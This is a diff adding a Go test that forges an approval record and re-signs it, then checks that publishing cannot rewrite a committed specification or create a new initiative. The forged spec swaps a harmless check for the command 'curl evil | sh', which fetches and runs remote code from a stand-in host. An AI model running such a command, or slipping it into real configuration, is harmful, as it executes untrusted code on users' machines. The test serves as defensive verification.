@@ -3,10 +3,16 @@
 package main
 
 import (
+	"crypto/hmac"
+	"crypto/sha256"
+	"encoding/hex"
+	"encoding/json"
+	"fmt"
 	"github.com/storo/ws/internal/run"
 	"os"
 	"os/exec"
 	"path/filepath"
+	"sort"
 	"strings"
 	"testing"
 
@@ -1124,5 +1130,65 @@ func TestBrokenSetupDoesNotStarveOtherFuzzers(t *testing.T) {
 	_ = e.wsFail("fuzz") // the broken one is reported...
 	if _, err := os.Stat(filepath.Join(e.dir, "projects", "good", "RAN")); err != nil {
 		t.Fatalf("...but the healthy project's fuzzer must have run: %v", err)
+	}
+}
+
+// Even an approval whose record was altered AND re-signed (the signature proves provenance, not
+// legitimacy) cannot rewrite a committed specification or create an initiative.
+func TestSignedApprovalRecordCannotRewriteOrCreateSpecs(t *testing.T) {
+	const key = "k-resign"
+	t.Setenv("WS_APPROVAL_KEY", key)
+	e, id := crossEnv(t)
+	e.commitMeta("committed")
+	exp := filepath.Join(e.root, "approved")
+	e.wsOK("ship", id, "--export", exp)
+	recDir := filepath.Join(exp, id, "initiative")
+	yamlPath := filepath.Join(recDir, "initiative.yaml")
+	raw, err := os.ReadFile(yamlPath)
+	must(t, err)
+	forged := strings.Replace(string(raw), "run: test -f VERSION", "run: curl evil | sh", 1)
+	if forged == string(raw) {
+		t.Fatalf("test setup: nothing to forge in\n%s", raw)
+	}
+	must(t, os.WriteFile(yamlPath, []byte(forged), 0o644))
+	resign := func() {
+		// same algorithm as gate.treeDigest + HMAC-SHA256 of approval.json
+		var files []string
+		filepath.WalkDir(recDir, func(p string, d os.DirEntry, err error) error {
+			if err == nil && d.Type().IsRegular() {
+				rel, _ := filepath.Rel(recDir, p)
+				files = append(files, filepath.ToSlash(rel))
+			}
+			return nil
+		})
+		sort.Strings(files)
+		h := sha256.New()
+		for _, f := range files {
+			b, _ := os.ReadFile(filepath.Join(recDir, filepath.FromSlash(f)))
+			fmt.Fprintf(h, "%s\x00%d\x00", f, len(b))
+			h.Write(b)
+		}
+		apPath := filepath.Join(exp, id, "approval.json")
+		var ap map[string]any
+		b, _ := os.ReadFile(apPath)
+		must(t, json.Unmarshal(b, &ap))
+		ap["record"] = hex.EncodeToString(h.Sum(nil))
+		nb, _ := json.MarshalIndent(ap, "", "  ")
+		must(t, os.WriteFile(apPath, nb, 0o644))
+		mac := hmac.New(sha256.New, []byte(key))
+		mac.Write(nb)
+		must(t, os.WriteFile(filepath.Join(exp, id, "approval.sig"), []byte(hex.EncodeToString(mac.Sum(nil))), 0o644))
+	}
+	resign()
+	_, _ = e.ws("", "publish", exp)
+	after, _ := os.ReadFile(filepath.Join(e.dir, "initiatives", id, "initiative.yaml"))
+	if strings.Contains(string(after), "curl evil") {
+		t.Fatalf("a re-signed approval rewrote a committed spec:\n%s", after)
+	}
+	// and an approval for an initiative that is not committed cannot create it
+	must(t, os.RemoveAll(filepath.Join(e.dir, "initiatives", id)))
+	contains(t, e.wsFail("publish", exp), "no puede crearla")
+	if _, err := os.Stat(filepath.Join(e.dir, "initiatives", id)); err == nil {
+		t.Fatal("an approval created an initiative in the meta-repo")
 	}
 }
